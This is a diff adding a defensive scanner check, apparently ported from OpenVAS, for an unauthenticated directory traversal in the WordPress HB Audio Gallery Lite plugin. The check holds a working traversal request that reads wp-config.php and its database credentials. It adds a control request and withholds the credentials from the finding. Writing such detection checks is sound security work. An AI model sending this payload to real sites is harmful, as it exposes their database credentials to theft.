@@ -1,0 +1,107 @@
+# WordPress HB Audio Gallery Lite audio-download.php file_path directory traversal (no CVE)
+#
+# The HB Audio Gallery Lite plugin sends the file named by the "file_path"
+# parameter of gallery/audio-download.php without confining it, so ../ sequences
+# download any file the web server user can read; the WordPress wp-config.php four
+# levels up is the benign proof used here.
+#
+# Detection (read-only), under the web root, /wordpress, /wp and /blog:
+#   GET <dir>/wp-content/plugins/hb-audio-gallery-lite/gallery/audio-download.php?file_path=../../../../wp-config.php&file_size=10
+#   must answer with the wp-config.php constants "DB_NAME", "DB_USER" and
+#   "DB_PASSWORD". The reply is checked in a script step and its content is never
+#   copied into the finding. QoD 75.
+#
+# Improvements over the reference check (2016/gb_wordpress_hb_audio_gallery_lite_dir_trav_vuln.nasl):
+#   - A control request (an absent random file name through the same vector) must
+#     not carry the same constants, so a responder that serves them on every
+#     request is not reported (fail-closed).
+#   - The configuration content (database credentials) is never copied into the
+#     finding.
+#
+# Ported from OpenVAS/Greenbone NVT 2016/gb_wordpress_hb_audio_gallery_lite_dir_trav_vuln.nasl (GPL-2.0-only).
+uid: c3730b27-9031-41d1-992d-ac844ff088a6
+name: "WordPress HB Audio Gallery Lite audio-download.php directory traversal"
+description: |
+  Tests WordPress sites running the HB Audio Gallery Lite plugin for the
+  unauthenticated directory traversal in the file_path parameter of
+  gallery/audio-download.php. Under the web root, /wordpress, /wp and /blog the
+  feed requests the script with file_path set to ../../../../wp-config.php and
+  reports the site when the reply carries the DB_NAME, DB_USER and DB_PASSWORD
+  constants of wp-config.php. A control request for an absent random file name
+  through the same vector must not carry them, so a server that answers every
+  request the same way is not reported. The content of wp-config.php, which holds
+  the database credentials, is not copied into the finding.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [wordpress, hb-audio-gallery-lite, directory-traversal, path-traversal, file-read, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  # ── Loop group: every following step runs once per directory. ──────────
+  - id: init-dl
+    action: set_var
+    var_name: dl_r
+    var_value: {status: 0, body: ""}
+    loop:
+      var: t
+      over:
+        - {d: ""}
+        - {d: "/wordpress"}
+        - {d: "/wp"}
+        - {d: "/blog"}
+
+  - id: init-ctrl
+    action: set_var
+    var_name: ctrl_r
+    var_value: {status: 0, body: ""}
+
+  - id: read-config
+    action: http_request
+    method: GET
+    path: "{{t.d}}/wp-content/plugins/hb-audio-gallery-lite/gallery/audio-download.php?file_path=../../../../wp-config.php&file_size=10"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: dl_r
+
+  - id: control
+    action: http_request
+    method: GET
+    path: "{{t.d}}/wp-content/plugins/hb-audio-gallery-lite/gallery/audio-download.php?file_path=../../../../noctis-absent-{{oob_token}}.php&file_size=10"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'dl_r.status == 200'
+    store_as: ctrl_r
+
+  # The verdict is computed here so that the body never reaches the finding.
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(dl_r.body) == "string" { dl_r.body } else { "" };
+      let c = if type_of(ctrl_r.body) == "string" { ctrl_r.body } else { "" };
+      let hit = dl_r.status == 200 && stridx(b, "DB_NAME") >= 0 && stridx(b, "DB_USER") >= 0 && stridx(b, "DB_PASSWORD") >= 0;
+      let ctl = ctrl_r.status != 0 && stridx(c, "DB_NAME") < 0 && stridx(c, "DB_PASSWORD") < 0;
+      #{ ok: hit && ctl }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "WordPress HB Audio Gallery Lite audio-download.php directory traversal"
+        description: "An unauthenticated request to gallery/audio-download.php of the HB Audio Gallery Lite plugin with file_path set to ../../../../wp-config.php returned the WordPress configuration file, while the same request for an absent file did not. The same flaw downloads any other file the web server user can read."
+        remediation: "Remove the HB Audio Gallery Lite plugin or update it to a release that confines audio-download.php to the audio files, and change the database credentials and keys held in wp-config.php, which are exposed."
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "{{t.d}}/wp-content/plugins/hb-audio-gallery-lite/gallery/audio-download.php with file_path set to ../../../../wp-config.php returned the wp-config.php constants; the control request for an absent file returned none (content not copied)"
+      stop: true
